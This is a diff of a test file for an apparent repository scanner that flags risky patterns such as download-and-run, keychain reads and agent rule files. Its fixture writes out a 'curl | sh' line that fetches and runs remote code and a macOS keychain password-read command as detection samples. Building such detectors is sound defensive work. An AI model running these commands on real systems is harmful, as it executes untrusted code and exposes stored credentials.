@@ -134,7 +134,7 @@ def test_a_file_that_cannot_be_read_is_named(tmp_path, run):
     assert why.pop(".github/workflows/ci.yml") == "tool folders" and why.pop("tests/x.sh") == "tests"
     assert why == {"llms.txt": "settings and text", "package.json": "settings and text"}
     assert found["doors"] == [{"id": "access-wider", "file": ".github/workflows/ci.yml", "line": 1}]
-    assert found["doors_held"] == ["keys-read", "net-out", "outside-in"]
+    assert found["doors_held"] == ["outside-in"]
     assert files["explained"] == ["ok.go", "part.js"]
     assert files["no_function"] == ["empty.py"]
     assert {row["file"] for row in files["unreadable"]} == {"bad.go", "bad.py", "bad.sh"}
@@ -467,7 +467,7 @@ def test_the_other_outcomes_of_each_function_are_listed(tmp_path, run):
 
 def test_the_doors_are_the_ones_a_change_report_reads_without_the_held_kinds():
     shell = "curl -s https://get.example.invalid/i.sh | sh\nsecurity find-generic-password -s x -w\n"
-    assert doors(shell, "run.sh") == ([("download-run", 1)], [], [])
+    assert doors(shell, "run.sh") == ([("download-run", 1), ("keys-read", 2)], [], [])
     assert doors("Do this.\nAnd that.\n", "CLAUDE.md") == ([("agent-rules", 1)], [], [])
     assert too_long("\n" * 10001, "a/package.json") and not too_long("\n" * 10001, "a.py")
 
